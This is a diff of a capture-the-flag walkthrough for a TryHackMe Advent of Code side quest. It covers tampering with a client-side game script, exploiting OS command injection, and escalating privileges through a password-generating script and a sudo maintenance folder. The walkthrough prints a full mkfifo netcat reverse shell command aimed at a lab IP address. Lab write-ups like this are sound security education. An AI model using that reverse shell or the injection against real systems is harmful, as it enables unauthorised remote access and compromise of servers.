@@ -1,3 +1,5 @@
+# SQ1 The Unwinnable Game THM AoC
+
 The first sidequest for AoC 2026 is an unbeatable game that has locked away the towns files behind it.
 
 The first step is to understand what the target is running with an nmap scan
@@ -46,68 +48,66 @@ PORT      STATE SERVICE VERSION
 
 Two ports are open SSH and a website on port 31337 (not the default port we expect the website to be on) lets see whats on there.
 
-![](Attachments/Pasted%20image%2020261206150157.png)
+![](<.gitbook/assets/Pasted image 20261206150157.png>)
 
 We're presented with the game, lets try to beat it. The game seems to be rigged and is unbeatable, if they don't want to play fair lets try to influence the game.
 
-![](Attachments/Pasted%20image%2020261206150741.png)
+![](<.gitbook/assets/Pasted image 20261206150741.png>)
 
 The games script is client-side in the `game.js` script, this means we can manipulate the code so we can win. Right-click the script then Add override script.
 
-![](Attachments/Pasted%20image%2020261206151137.png)
+![](<.gitbook/assets/Pasted image 20261206151137.png>)
 
 Here we have changed the score to 100 in the `startGame()` function, lets see if we win.
 
-![](Attachments/Pasted%20image%2020261206151507.png)
+![](<.gitbook/assets/Pasted image 20261206151507.png>)
 
 We've been redirected to the `/vault` and have achieved our first flag and we have also found a file recovery system. Lets see if its susceptible to injection.
 
-![](Attachments/Pasted%20image%2020261206151623.png)
+![](<.gitbook/assets/Pasted image 20261206151623.png>)
 
 We've got confirmation of OS injection and we can see the user that is running the website is `relay`, lets have a look where we are and what files we can see.
 
-![](Attachments/Pasted%20image%2020261206151742.png)
+![](<.gitbook/assets/Pasted image 20261206151742.png>)
 
 We've got a `user.txt` file lets look inside.
 
-![](Attachments/Pasted%20image%2020261206151910.png)
+![](<.gitbook/assets/Pasted image 20261206151910.png>)
 
-Our second flag from OS  injection, let's get a permanent foothold on the server and find out who's behind this game.
+Our second flag from OS injection, let's get a permanent foothold on the server and find out who's behind this game.
 
-![](Attachments/Pasted%20image%2020261206152714.png)
+![](<.gitbook/assets/Pasted image 20261206152714.png>)
 
-We'll set up our listener to catch the connection and we'll use mkfifo reverse shell `rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.82.114.115 9001 >/tmp/f` through the OS injection. 
+We'll set up our listener to catch the connection and we'll use mkfifo reverse shell `rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.82.114.115 9001 >/tmp/f` through the OS injection.
 
-![](Attachments/Pasted%20image%2020261206153650.png)
+![](<.gitbook/assets/Pasted image 20261206153650.png>)
 
 We now have a connection to the server with our reverse shell and can start to look through the files on the server with an interactive shell.
 
-![](Attachments/Pasted%20image%2020261206154707.png)
+![](<.gitbook/assets/Pasted image 20261206154707.png>)
 
 Looking in `/opt/cypher_stream` we can find our next flag. Looking in `keygen.py` it looks like this is generating a new password for the operator account each time it is ran with the salt right there, lets run it and see if we can SSH as the operator.
 
-![](Attachments/Pasted%20image%2020261206154857.png)
-![](Attachments/Pasted%20image%2020261206154916.png)
+![](<.gitbook/assets/Pasted image 20261206154857.png>) ![](<.gitbook/assets/Pasted image 20261206154916.png>)
 
 Lets try this password. We don't have the public key lets try switching to the operator instead.
 
-![](Attachments/Pasted%20image%2020261206155314.png)
+![](<.gitbook/assets/Pasted image 20261206155314.png>)
 
-And we are now the operator allowing us to look in there home directory for the last two flags. We find one in the home directory `operator.txt`
-![](Attachments/Pasted%20image%2020261206155452.png)
+And we are now the operator allowing us to look in there home directory for the last two flags. We find one in the home directory `operator.txt` ![](<.gitbook/assets/Pasted image 20261206155452.png>)
 
 Reading the README we can run sudo commands by dropping them into the maintenance folder
 
-![](Attachments/Pasted%20image%2020261206155633.png)
+![](<.gitbook/assets/Pasted image 20261206155633.png>)
 
-![](Attachments/Pasted%20image%2020261206160209.png)
+![](<.gitbook/assets/Pasted image 20261206160209.png>)
 
 We have confirmed this and can see the root.txt, lets try reading it.
 
-![](Attachments/Pasted%20image%2020261206160357.png)
+![](<.gitbook/assets/Pasted image 20261206160357.png>)
 
 And now we have the final root flag.
 
-# Conclusion
+## Conclusion
 
 We ran a nmap scan and discovered a web application with an impossible game. We changed the javascript code which was loaded client-side to let us win. This revealed `/vault` the input field allowed for OS injection, using this we managed to get a reverse shell into the server. We found a python script that allowed a new password to be generated for the operator account elevating our privileges, this account had access to the maintenance folder which allowed for sudo commands to be ran.
